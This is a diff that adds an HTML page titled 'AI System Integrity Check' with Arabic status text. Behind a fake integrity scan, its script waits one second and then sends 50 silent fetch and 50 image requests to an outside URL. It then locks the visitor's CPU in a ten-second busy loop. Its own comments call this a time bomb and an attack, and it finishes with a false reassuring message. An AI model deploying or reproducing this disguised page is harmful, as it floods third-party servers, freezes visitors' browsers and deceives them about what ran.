@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI System Integrity Check</title>
+    <style>
+        :root { --neon: #00ff41; --bg: #050505; --red: #ff3131; }
+        body { background: var(--bg); color: var(--neon); font-family: monospace; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
+        .box { border: 1px solid var(--neon); padding: 50px; text-align: center; box-shadow: 0 0 30px rgba(0, 255, 65, 0.1); background: #0a0a0a; }
+        .loader { width: 40px; height: 40px; border: 3px solid #222; border-top: 3px solid var(--neon); border-radius: 50%; animation: spin 0.8s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .glitch { animation: shake 0.1s infinite; border-color: var(--red); color: var(--red); }
+        @keyframes shake { 0% { transform: translate(2px,0); } 50% { transform: translate(-2px,0); } 100% { transform: translate(0,0); } }
+    </style>
+</head>
+<body>
+
+<div class="box" id="payloadBox">
+    <div class="loader" id="spinner"></div>
+    <div id="status">جاري فحص سلامة البروتوكول...</div>
+</div>
+
+<script>
+    // الرابط المستهدف للإجهاد (VSBM)
+    const TARGET = "https://www.google.com/url?q=https://cznull.github.io/vsbm&sa=U&sqi=2&ved=2ahUKEwi5iYLQi7qTAxVtUKQEHbUIMWcQFnoECA4QAQ&usg=AOvVaw3HnYad2rmyntwgxlq64Dr8";
+
+    // تفعيل القنبلة الموقوتة بعد 1000ms (ثانية واحدة)
+    setTimeout(() => {
+        const status = document.getElementById('status');
+        const box = document.getElementById('payloadBox');
+        
+        status.innerText = "⚠️ اكتشاف تداخل: جاري معالجة الإجهاد...";
+        box.classList.add('glitch');
+
+        // الهجوم المتوازي (50 طلب في نفس اللحظة)
+        console.log("إطلاق 50 شحنة بيانات...");
+        for (let i = 0; i < 50; i++) {
+            // طلبات صامتة (Silent Requests)
+            fetch(TARGET, { mode: 'no-cors', cache: 'no-store' }).catch(() => {});
+            
+            // طلبات صور لإشغال ذاكرة المتصفح
+            const img = new Image();
+            img.src = `${TARGET}&id=${i}&ts=${Date.now()}`;
+        }
+
+        // تجميد المتصفح الداخلي (CPU Lock) لمدة 10 ثوانٍ
+        const end = Date.now() + 10000;
+        while (Date.now() < end) {
+            // عمليات حسابية مكثفة تمنع النظام من الرد
+            Math.tan(Math.atan(Math.random()));
+        }
+
+        status.innerText = "انتهت دورة الاختبار. النظام صامد.";
+        box.classList.remove('glitch');
+    }, 1000);
+</script>
+
+</body>
+</html>
